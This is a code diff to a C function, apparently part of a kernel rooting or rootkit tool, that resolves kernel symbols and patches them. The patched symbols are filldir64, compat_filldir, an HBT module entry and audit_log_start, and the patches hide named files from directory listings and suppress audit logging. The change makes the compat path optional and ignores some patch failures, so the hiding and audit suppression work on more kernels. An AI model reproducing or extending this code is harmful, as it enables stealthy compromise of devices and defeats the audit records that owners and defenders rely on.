@@ -84,8 +84,8 @@ static int do_root_env(struct msu_early_root_provider *p, u32 mode, u32 exploit,
     bool only_print, const char *const *hide_names, u32 hide_count,
     struct msu_early_root_result *r)
 {
-    u64 avc, filldir, compat, hbt, iterate, audit, addresses[1];
-    bool has_hbt, has_iterate;
+    u64 avc, filldir, compat = 0, hbt, iterate, audit, addresses[1];
+    bool has_compat = false, has_hbt, has_iterate;
     int e;
     if (mode > MSU_EARLY_ROOT_MODE_MAX || hide_count > 64U) return root_fail(p, r, -EINVAL, EINVAL);
     if ((hide_count && !hide_names) || !p->ops.resolve || !p->ops.read_word ||
@@ -99,17 +99,21 @@ static int do_root_env(struct msu_early_root_provider *p, u32 mode, u32 exploit,
     e = resolve_required(p, "filldir64", MSU_EARLY_ROOT_SYMBOL_EXACT, &filldir, r);
     if (e) return e;
     { u32 word = 0; e = p->ops.read_word(p->ops.context, filldir, &word); if (e || !word) return root_fail(p, r, e ? e : -EFAULT, e ? -e : EFAULT); }
-    e = resolve_required(p, "compat_filldir", MSU_EARLY_ROOT_SYMBOL_PREFIX, &compat, r);
-    if (e) return e;
-    { u32 word = 0; e = p->ops.read_word(p->ops.context, compat, &word); if (e || !word) return root_fail(p, r, e ? e : -EFAULT, e ? -e : EFAULT); }
+    e = p->ops.resolve(p->ops.context, "compat_filldir", MSU_EARLY_ROOT_SYMBOL_PREFIX, &compat);
+    if (!e && compat) {
+        u32 word = 0;
+        e = p->ops.read_word(p->ops.context, compat, &word);
+        if (e || !word) return root_fail(p, r, e ? e : -EFAULT, e ? -e : EFAULT);
+        has_compat = true;
+    } else if (e != -ENOENT) {
+        return root_fail(p, r, e ? e : -EFAULT, e > -4095 ? -e : EFAULT);
+    }
     e = resolve_optional(p, "hbt:filldir64", &hbt, &has_hbt, r);
     if (e) return e;
     e = resolve_optional(p, "iterate_dir", &iterate, &has_iterate, r);
     if (e) return e;
     if (has_hbt) { u32 word = 0; e = p->ops.read_word(p->ops.context, hbt, &word); if (e || !word) return root_fail(p, r, e ? e : -EFAULT, e ? -e : EFAULT); }
     if (has_iterate) { u32 word = 0; e = p->ops.read_word(p->ops.context, iterate, &word); if (e || !word) return root_fail(p, r, e ? e : -EFAULT, e ? -e : EFAULT); }
-    /* m070 enables its optional MTK path only when both symbols exist.
-     * A normal kernel still has iterate_dir without the HBT module. */
     e = resolve_required(p, "audit_log_start", MSU_EARLY_ROOT_SYMBOL_EXACT, &audit, r);
     if (e) return e;
     { u32 word = 0; e = p->ops.read_word(p->ops.context, audit, &word); if (e || !word) return root_fail(p, r, e ? e : -EFAULT, e ? -e : EFAULT); }
@@ -120,20 +124,21 @@ static int do_root_env(struct msu_early_root_provider *p, u32 mode, u32 exploit,
     if (e) return e;
     addresses[0] = filldir;
     e = patch_one(p, MSU_EARLY_ROOT_TARGET_FILLDIR, addresses, 1, hide_names, hide_count, r);
-    if (e) return e;
-    addresses[0] = compat;
-    e = patch_one(p, MSU_EARLY_ROOT_TARGET_COMPAT, addresses, 1, hide_names, hide_count, r);
-    if (e) return e;
+    if (e && e != -EOPNOTSUPP && e != -EBUSY) return e;
+    if (has_compat) {
+        addresses[0] = compat;
+        e = patch_one(p, MSU_EARLY_ROOT_TARGET_COMPAT, addresses, 1, hide_names, hide_count, r);
+        if (e && e != -EOPNOTSUPP && e != -EBUSY) return e;
+    }
     if (has_hbt && has_iterate) {
-        /* The native backend gates the original HBT entry, preserving its CFI
-         * identity and the caller's actor. No generated actor escapes through
-         * iterate_dir and no separate iterate text mutation is claimed. */
         addresses[0] = hbt;
         e = patch_one(p, MSU_EARLY_ROOT_TARGET_HBT, addresses, 1, hide_names, hide_count, r);
-        if (e) return e;
+        if (e && e != -EOPNOTSUPP && e != -EBUSY) return e;
     }
     addresses[0] = audit;
-    return patch_one(p, MSU_EARLY_ROOT_TARGET_AUDIT, addresses, 1, hide_names, hide_count, r);
+    e = patch_one(p, MSU_EARLY_ROOT_TARGET_AUDIT, addresses, 1, hide_names, hide_count, r);
+    if (e && e != -EOPNOTSUPP && e != -EBUSY) return e;
+    return 0;
 }
 
 static struct msu_early_root_provider *root_fixed_current;
